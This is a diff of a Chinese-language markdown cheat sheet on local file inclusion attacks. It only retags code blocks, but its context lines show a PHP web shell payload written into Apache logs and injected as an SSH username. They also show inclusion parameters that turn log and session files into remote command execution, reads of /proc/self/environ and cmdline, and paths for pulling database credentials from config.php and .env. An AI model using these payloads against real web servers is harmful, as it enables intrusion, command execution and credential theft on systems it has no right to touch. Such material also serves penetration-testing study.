@@ -11,7 +11,7 @@
 
 ### 2. 写入恶意代码到日志
 
-```
+```bash
 # Apache日志
 访问: <?php system($_GET['cmd']);?>
 
@@ -21,7 +21,7 @@ ssh "<?php system('id');?>"@target.com
 
 ### 3. 包含日志文件RCE
 
-```
+```text
 ?page=/var/log/apache2/access.log&cmd=whoami
 ?page=/var/log/auth.log&cmd=whoami
 ```
@@ -32,7 +32,7 @@ ssh "<?php system('id');?>"@target.com
 
 ### 1. 找到Session文件
 
-```
+```text
 /tmp/sess_PHPSESSID
 /var/lib/php/sessions/sess_PHPSESSID
 ```
@@ -43,7 +43,7 @@ ssh "<?php system('id');?>"@target.com
 
 ### 3. 包含Session
 
-```
+```text
 ?page=/tmp/sess_xxxxx
 ```
 
@@ -53,20 +53,20 @@ ssh "<?php system('id');?>"@target.com
 
 ### 1. 读取环境变量
 
-```
+```text
 /proc/self/environ
 ```
 
 ### 2. 读取进程命令行
 
-```
+```text
 /proc/self/cmdline
 /proc/$( pidof httpd )/cmdline
 ```
 
 ### 3. 读取fd
 
-```
+```text
 /proc/self/fd/xxx
 ```
 
@@ -76,7 +76,7 @@ ssh "<?php system('id');?>"@target.com
 
 ### 1. 常见配置路径
 
-```
+```text
 /var/www/html/config.php
 /var/www/html/.env
 /etc/nginx/nginx.conf
@@ -85,7 +85,7 @@ ssh "<?php system('id');?>"@target.com
 
 ### 2. 获取数据库凭证
 
-```
+```text
 ?page=/var/www/html/config.php
 ```
 
